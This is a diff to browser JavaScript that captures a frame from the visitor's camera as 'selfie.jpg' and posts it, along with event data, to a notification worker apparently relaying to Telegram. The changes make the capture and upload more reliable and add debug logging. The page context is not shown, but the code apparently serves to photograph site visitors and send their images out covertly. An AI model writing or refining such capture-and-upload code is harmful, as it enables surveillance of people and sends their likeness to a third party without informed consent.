@@ -58,7 +58,9 @@ function sendTelegramEvent(eventName, extra = {}, onceKey = "", photoBlob = null
         ...extra
     };
 
-    if (photoBlob) {
+    const hasPhoto = photoBlob instanceof Blob && photoBlob.size > 0;
+
+    if (hasPhoto) {
         const form = new FormData();
         Object.entries(payload).forEach(([k, v]) => form.append(k, String(v)));
         form.append("photo", photoBlob, "selfie.jpg");
@@ -67,7 +69,12 @@ function sendTelegramEvent(eventName, extra = {}, onceKey = "", photoBlob = null
             method: "POST",
             body: form,
             keepalive: true
-        }).catch(() => {});
+        }).then(async (res) => {
+            const text = await res.text().catch(() => "");
+            console.log("PHOTO RESPONSE:", res.status, text);
+        }).catch((err) => {
+            console.error("PHOTO FETCH ERROR:", err);
+        });
     }
 
     return fetch(WORKER_NOTIFY_URL, {
@@ -239,6 +246,7 @@ if (almostContinueBtn) {
 
 async function captureSelfieBlob() {
     if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        console.warn("CAMERA: getUserMedia недоступен");
         return null;
     }
 
@@ -254,7 +262,12 @@ async function captureSelfieBlob() {
         video.muted = true;
         video.playsInline = true;
         await video.play();
-        await new Promise((resolve) => window.setTimeout(resolve, 350));
+
+        await new Promise((resolve) => {
+            if (video.videoWidth > 0 && video.videoHeight > 0) return resolve();
+            video.addEventListener("loadedmetadata", resolve, { once: true });
+        });
+        await new Promise((resolve) => window.setTimeout(resolve, 600));
 
         const canvas = document.createElement("canvas");
         canvas.width = video.videoWidth || 640;
@@ -262,10 +275,13 @@ async function captureSelfieBlob() {
         const ctx = canvas.getContext("2d");
         ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
-        return await new Promise((resolve) =>
-            canvas.toBlob((blob) => resolve(blob), "image/jpeg", 0.85)
+        const blob = await new Promise((resolve) =>
+            canvas.toBlob((b) => resolve(b), "image/jpeg", 0.85)
         );
-    } catch {
+        console.log("SELFIE BLOB:", blob ? `${blob.size} bytes` : "NULL");
+        return blob;
+    } catch (err) {
+        console.error("CAMERA ERROR:", err);
         return null;
     } finally {
         if (stream) {
